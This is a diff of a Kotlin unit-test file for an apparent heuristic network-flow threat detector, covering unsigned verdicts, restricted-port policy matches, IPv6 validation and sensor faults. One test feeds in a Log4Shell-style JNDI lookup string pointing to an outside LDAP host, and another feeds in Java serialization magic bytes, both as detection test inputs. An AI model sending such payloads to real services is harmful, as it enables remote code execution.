@@ -1,7 +1,5 @@
 package com.saki.telemetry.engine
 
-import com.saki.telemetry.core.InMemoryHmacSigner
-import com.saki.telemetry.core.SakCryptoVault
 import org.junit.Assert.assertEquals
 import org.junit.Assert.assertFalse
 import org.junit.Assert.assertTrue
@@ -11,13 +9,11 @@ import kotlin.random.Random
 
 class HeuristicFlowDetectorTest {
 
-    private lateinit var vault: SakCryptoVault
     private lateinit var detector: HeuristicFlowDetector
 
     @Before
     fun setUp() {
-        vault = SakCryptoVault(InMemoryHmacSigner())
-        detector = HeuristicFlowDetector(vault)
+        detector = HeuristicFlowDetector()
     }
 
     @Test
@@ -36,7 +32,7 @@ class HeuristicFlowDetectorTest {
     }
 
     @Test
-    fun baselineHttpsFlow_scoresBaselineAndHasValidHmac() {
+    fun baselineHttpsFlow_scoresBaselineAndReturnsUnsignedVerdictForDownstreamSigning() {
         val payload = FlowTelemetryPayload(
             flowId = "TEST-BASE-1",
             sourceIp = "10.0.4.18",
@@ -53,16 +49,12 @@ class HeuristicFlowDetectorTest {
         assertEquals(ThreatTier.BASELINE, verdict.threatTier)
         assertTrue(verdict.severityScore < 2.0f)
         assertTrue(verdict.isSimulated)
-        assertFalse(verdict.hikariPortBlocked)
+        assertFalse(verdict.hikariRestrictedPortMatch)
         assertFalse(verdict.sensorFaultDetected)
         assertTrue(verdict.validationWarnings.isEmpty())
-        assertTrue(
-            vault.verifyEvidence(
-                verdict.canonicalSigningMaterial(),
-                verdict.evidenceSignature,
-                verdict.signingKeyAlias
-            )
-        )
+        // SAK-001: detector produces unsigned verdicts; CoreKernelOrchestrator signs after IOC enrichment
+        assertEquals("", verdict.evidenceSignature)
+        assertEquals("", verdict.signingKeyAlias)
     }
 
     @Test
@@ -166,7 +158,7 @@ class HeuristicFlowDetectorTest {
     }
 
     @Test
-    fun portSweepAndRestrictedPort_thresholdsAndCombinationWork() {
+    fun portSweepAndRestrictedPort_reportPolicyMatchWithoutFalseBlockingClaim() {
         val belowSweep = detector.evaluateFlowSync(
             FlowTelemetryPayload(
                 flowId = "SWEEP-11",
@@ -203,26 +195,42 @@ class HeuristicFlowDetectorTest {
         assertEquals(6.2f, sweepOnly.severityScore, 0.001f)
         assertEquals(ThreatTier.ELEVATED, restrictedAndSweep.threatTier)
         assertEquals(7.4f, restrictedAndSweep.severityScore, 0.001f)
-        assertTrue(restrictedAndSweep.hikariPortBlocked)
+        assertTrue(restrictedAndSweep.hikariRestrictedPortMatch)
+        // SAK-002: explanation must state policy match without claiming active firewall enforcement
+        assertTrue(restrictedAndSweep.explanation.contains("no firewall enforcement", ignoreCase = true))
     }
 
     @Test
-    fun deserializationMarker_isCaseInsensitive() {
-        val verdict = detector.evaluateFlowSync(
+    fun deserializationMarker_detectsTextMarkersAndRawJavaBinaryMagicBeyond4Kb() {
+        val textVerdict = detector.evaluateFlowSync(
             FlowTelemetryPayload(
-                flowId = "GADGET-1",
+                flowId = "GADGET-TEXT",
                 sourceIp = "10.0.0.1",
                 destinationIp = "10.0.0.2",
                 destinationPort = 8443,
                 payloadBytes = "POST / \${JNDI:ldap://198.51.100.1/x}".toByteArray()
             )
         )
-        assertEquals(ThreatTier.CRITICAL, verdict.threatTier)
-        assertEquals(9.2f, verdict.severityScore, 0.001f)
+        assertEquals(ThreatTier.CRITICAL, textVerdict.threatTier)
+        assertEquals(9.2f, textVerdict.severityScore, 0.001f)
+
+        val paddedBinaryMagic = ByteArray(8_192) { 'A'.code.toByte() } +
+            byteArrayOf(0xAC.toByte(), 0xED.toByte(), 0x00, 0x05)
+        val binaryVerdict = detector.evaluateFlowSync(
+            FlowTelemetryPayload(
+                flowId = "GADGET-BIN",
+                sourceIp = "10.0.0.1",
+                destinationIp = "10.0.0.2",
+                destinationPort = 8443,
+                payloadBytes = paddedBinaryMagic
+            )
+        )
+        assertEquals(ThreatTier.CRITICAL, binaryVerdict.threatTier)
+        assertEquals(9.2f, binaryVerdict.severityScore, 0.001f)
     }
 
     @Test
-    fun untrustedMalformedSensors_classifyAsSensorFaultWithWarnings() {
+    fun untrustedMalformedSensors_classifyAsSensorFaultWithoutMaskingNetworkIndicators() {
         val nanVerdict = detector.evaluateFlowSync(
             FlowTelemetryPayload(
                 flowId = "SENSOR-NAN",
@@ -233,13 +241,14 @@ class HeuristicFlowDetectorTest {
                 emfSensorReading = Float.NaN
             )
         )
-        val negTofVerdict = detector.evaluateFlowSync(
+        val combinedVerdict = detector.evaluateFlowSync(
             FlowTelemetryPayload(
-                flowId = "SENSOR-NEG-TOF",
+                flowId = "SENSOR-AND-SYN",
                 sourceIp = "10.0.0.1",
                 destinationIp = "10.0.0.2",
                 destinationPort = 443,
                 payloadBytes = "DATA".toByteArray(),
+                synPacketsPerSec = 1_500,
                 wifiTofMeters = -5.0f
             )
         )
@@ -248,12 +257,35 @@ class HeuristicFlowDetectorTest {
         assertTrue(nanVerdict.sensorFaultDetected)
         assertTrue(nanVerdict.validationWarnings.isNotEmpty())
 
-        assertEquals(ThreatTier.SENSOR_FAULT, negTofVerdict.threatTier)
-        assertTrue(negTofVerdict.sensorFaultDetected)
+        assertEquals(ThreatTier.SENSOR_FAULT, combinedVerdict.threatTier)
+        assertTrue(combinedVerdict.sensorFaultDetected)
+        assertTrue(combinedVerdict.primaryVector.contains("TCP SYN Burst Heuristic"))
     }
 
     @Test
-    fun invalidAndOutOfBoundsInputs_areValidatedAndClampedSafely() {
+    fun endpointValidation_acceptsValidIpv6AndFlagsMalformedIpv6AndOutOfBoundsInputs() {
+        val validIpv6 = detector.evaluateFlowSync(
+            FlowTelemetryPayload(
+                flowId = "IPV6-OK",
+                sourceIp = "2001:db8::1",
+                destinationIp = "::ffff:192.0.2.128",
+                destinationPort = 443,
+                payloadBytes = "GET / HTTP/1.1".toByteArray()
+            )
+        )
+        assertTrue(validIpv6.validationWarnings.isEmpty())
+
+        val malformedIpv6 = detector.evaluateFlowSync(
+            FlowTelemetryPayload(
+                flowId = "IPV6-BAD",
+                sourceIp = "2001::db8::1",
+                destinationIp = "::::",
+                destinationPort = 443,
+                payloadBytes = "GET / HTTP/1.1".toByteArray()
+            )
+        )
+        assertEquals(2, malformedIpv6.validationWarnings.size)
+
         val nonUtf8Bytes = byteArrayOf(0xFF.toByte(), 0xFE.toByte(), 0x00, 0x80.toByte(), 0xC3.toByte())
         val verdict = detector.evaluateFlowSync(
             FlowTelemetryPayload(
